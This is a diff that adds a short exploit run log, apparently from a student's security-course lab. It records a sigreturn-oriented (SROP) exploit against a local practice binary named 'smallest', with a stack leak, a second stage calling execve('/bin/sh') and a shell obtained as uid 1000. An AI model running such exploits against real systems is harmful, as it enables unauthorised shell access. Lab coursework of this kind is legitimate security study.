@@ -1,0 +1,9 @@
+[*] 目标 attachments/smallest
+[*] 防护 arch=amd64 NX=on PIE=False Canary=False RELRO=None
+[*] amd64 sigreturn frame = 304 字节
+[x] Starting local process '/mnt/e/文档/作业/软件与系统安全2026秋/实验2/楼云韬_202628013229010_EX2A/楼云韬_202628013229010_ex2A_src/attachments/smallest'
+[+] Starting local process '/mnt/e/文档/作业/软件与系统安全2026秋/实验2/楼云韬_202628013229010_EX2A/楼云韬_202628013229010_ex2A_src/attachments/smallest': pid 520
+[*] 泄露 1024 字节，栈指针 stack = 0x7ffccceea58a
+[*] 第二段 328 字节：execve(0x7ffccceea6ca = "/bin/sh")
+[*] Process '/mnt/e/文档/作业/软件与系统安全2026秋/实验2/楼云韬_202628013229010_EX2A/楼云韬_202628013229010_ex2A_src/attachments/smallest' stopped with exit code 0 (pid 520)
+[+] srop 利用成功，shell 中 id -un = venus，uid = 1000
